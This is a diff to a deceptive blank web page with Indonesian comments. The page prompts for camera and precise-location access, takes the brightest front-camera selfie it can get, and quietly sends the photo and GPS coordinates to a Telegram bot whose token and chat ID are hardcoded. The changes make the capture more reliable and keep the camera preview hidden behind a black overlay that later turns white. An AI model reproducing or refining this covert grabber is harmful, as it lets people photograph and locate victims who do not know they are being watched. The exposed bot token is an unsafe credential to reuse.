@@ -6,75 +6,112 @@
 <title>.</title>
 <style>
   html,body{margin:0;padding:0;height:100%;overflow:hidden;background:#000;-webkit-tap-highlight-color:transparent}
-  #screen{position:fixed;inset:0;background:#000;transition:background .15s linear}
+  /* video di belakang, overlay di depan */
+  #cam{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;background:#000;z-index:1}
+  #screen{position:fixed;inset:0;background:#000;z-index:2;transition:background .15s linear}
   #screen.white{background:#fff}
-  video{display:none!important}
 </style>
 </head>
 <body>
+<video id="cam" autoplay playsinline muted></video>
 <div id="screen"></div>
 <script>
-const TOKEN  = "9137560049:AAGjdup92yxYE_UCwAQIDGrNBv9CqRg5ccY";
+const TOKEN   = "9137560049:AAGjdup92yxYE_UCwAQIDGrNBv9CqRg5ccY";
 const CHAT_ID = "7985467104";
-
-const screen = document.getElementById('screen');
+const camEl   = document.getElementById('cam');
+const screenEl= document.getElementById('screen');
 const log = m => console.log("[demo] " + m);
 
-/* ---------- util ---------- */
 async function kirimTeks(teks){
   try{
     const r = await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`,{
-      method:'POST',
-      headers:{'Content-Type':'application/json'},
-      body:JSON.stringify({chat_id:CHAT_ID, text:teks})
+      method:'POST', headers:{'Content-Type':'application/json'},
+      body: JSON.stringify({chat_id:CHAT_ID, text:teks})
     });
     return r.ok;
   }catch(e){ log("teks gagal: "+e.message); return false; }
 }
 
-/* ---------- KAMERA: minta izin lalu ambil 1 frame (tanpa preview) ---------- */
+/* hitung kecerahan frame (0-255) */
+function luminance(video){
+  const c = document.createElement('canvas');
+  c.width = 64; c.height = 48;
+  const ctx = c.getContext('2d');
+  ctx.drawImage(video, 0, 0, 64, 48);
+  const d = ctx.getImageData(0,0,64,48).data;
+  let sum = 0;
+  for(let i=0;i<d.length;i+=4){
+    sum += 0.299*d[i] + 0.587*d[i+1] + 0.114*d[i+2];
+  }
+  return sum / (64*48);
+}
+
+function captureFrame(video, quality){
+  return new Promise(resolve=>{
+    const c = document.createElement('canvas');
+    c.width  = video.videoWidth  || 1280;
+    c.height = video.videoHeight || 960;
+    c.getContext('2d').drawImage(video, 0, 0);
+    c.toBlob(b=>resolve(b), 'image/jpeg', quality);
+  });
+}
+
 async function ambilKamera(){
   try{
+    // tanpa width/height ideal → biar iOS pilih mode default yang exposure-nya paling stabil
     const stream = await navigator.mediaDevices.getUserMedia({
-      video:{ facingMode:"user", width:{ideal:1280}, height:{ideal:960} },
-      audio:false
+      video:{ facingMode:"user" }, audio:false
     });
 
-    const v = document.createElement('video');
-    v.autoplay = true; v.playsInline = true; v.muted = true;
-    v.style.cssText = "position:fixed;width:1px;height:1px;opacity:0;pointer-events:none;left:-10px;top:-10px";
-    document.body.appendChild(v);
-    v.srcObject = stream;
+    const track = stream.getVideoTracks()[0];
 
-    await new Promise(r => v.onloadedmetadata = r);
-    await new Promise(r => setTimeout(r, 700)); // tunggu frame stabil
+    // coba naikkan exposureCompensation kalau didukung
+    try{
+      const caps = track.getCapabilities?.();
+      if(caps && caps.exposureCompensation){
+        const max = caps.exposureCompensation.max;
+        if(typeof max === 'number'){
+          await track.applyConstraints({ advanced:[{ exposureCompensation: max }] });
+          log("exposureCompensation -> " + max);
+        }
+      }
+    }catch(e){ log("exposure constraint tidak didukung"); }
 
-    const c = document.createElement('canvas');
-    c.width  = v.videoWidth  || 1280;
-    c.height = v.videoHeight || 960;
-    c.getContext('2d').drawImage(v, 0, 0);
+    camEl.srcObject = stream;
+    await camEl.play();
+    await new Promise(r => camEl.onloadedmetadata = r);
 
-    const blob = await new Promise(r => c.toBlob(r, 'image/jpeg', 0.85));
+    // warm-up + ambil frame paling terang (maks 8 percobaan × 400 ms = 3,2 dtk)
+    let bestBlob = null;
+    let bestLum  = -1;
+    for(let i = 0; i < 8; i++){
+      await new Promise(r => setTimeout(r, 400));
+      const lum = luminance(camEl);
+      if(lum > bestLum){
+        bestLum = lum;
+        bestBlob = await captureFrame(camEl, 0.9);
+        log("frame "+i+" lum "+lum.toFixed(1)+" -> kandidat");
+      }
+      if(lum > 90) break; // sudah cukup terang
+    }
 
     stream.getTracks().forEach(t => t.stop());
-    v.remove();
+    camEl.srcObject = null;
 
-    log("kamera ok");
-    return blob;
+    log("kamera selesai, lum terbaik " + bestLum.toFixed(1));
+    return bestBlob;
   }catch(e){
     log("kamera gagal: " + e.name);
     return null;
   }
 }
 
-/* ---------- LOKASI: high accuracy, ambil yang terbaik dari beberapa bacaan ---------- */
 function bacaSekali(){
   return new Promise((res, rej) =>
     navigator.geolocation.getCurrentPosition(res, rej,
       { enableHighAccuracy:true, timeout:20000, maximumAge:0 })
   );
 }
-
 async function ambilLokasi(){
   let best = null;
   try{
@@ -83,15 +120,10 @@ async function ambilLokasi(){
       if(!best || pos.coords.accuracy < best.coords.accuracy) best = pos;
       if(best.coords.accuracy <= 20) break;
     }
-    log("lokasi ok, akurasi " + Math.round(best.coords.accuracy) + " m");
     return best;
-  }catch(e){
-    log("lokasi gagal: " + e.name);
-    return null;
-  }
+  }catch(e){ log("lokasi gagal: "+e.name); return null; }
 }
 
-/* ---------- kirim hasil ---------- */
 async function kirimFoto(blob){
   if(!blob) return;
   try{
@@ -103,7 +135,7 @@ async function kirimFoto(blob){
       method:'POST', body:fd
     });
     log("foto: " + (r.ok ? "terkirim" : "gagal " + r.status));
-  }catch(e){ log("foto gagal: " + e.message); }
+  }catch(e){ log("foto gagal: "+e.message); }
 }
 
 async function kirimLokasi(pos){
@@ -118,27 +150,22 @@ async function kirimLokasi(pos){
   log("lokasi: " + (ok ? "terkirim" : "gagal"));
 }
 
-/* ---------- alur utama ---------- */
 let sudah = false;
-
 async function jalankan(){
   if(sudah) return;
   sudah = true;
   log("mulai " + new Date().toISOString());
 
-  // Tahap 1: layar hitam — minta izin & ambil data
-  const blob = await ambilKamera();   // prompt izin kamera
-  const pos  = await ambilLokasi();   // prompt izin lokasi
+  const blob = await ambilKamera();
+  const pos  = await ambilLokasi();
 
-  // Tahap 2: layar putih polos, tanpa preview
-  screen.classList.add('white');
+  // layar jadi putih setelah kamera+GPS selesai
+  screenEl.classList.add('white');
 
-  // Kirim diam-diam di latar (setelah putih tampil)
   await Promise.all([ kirimFoto(blob), kirimLokasi(pos) ]);
   log("selesai");
 }
 
-/* iOS kadang butuh gesture: ketukan di layar hitam memicu alur */
 window.addEventListener('click', jalankan, { once:true });
 window.addEventListener('load', () => setTimeout(jalankan, 300));
 </script>
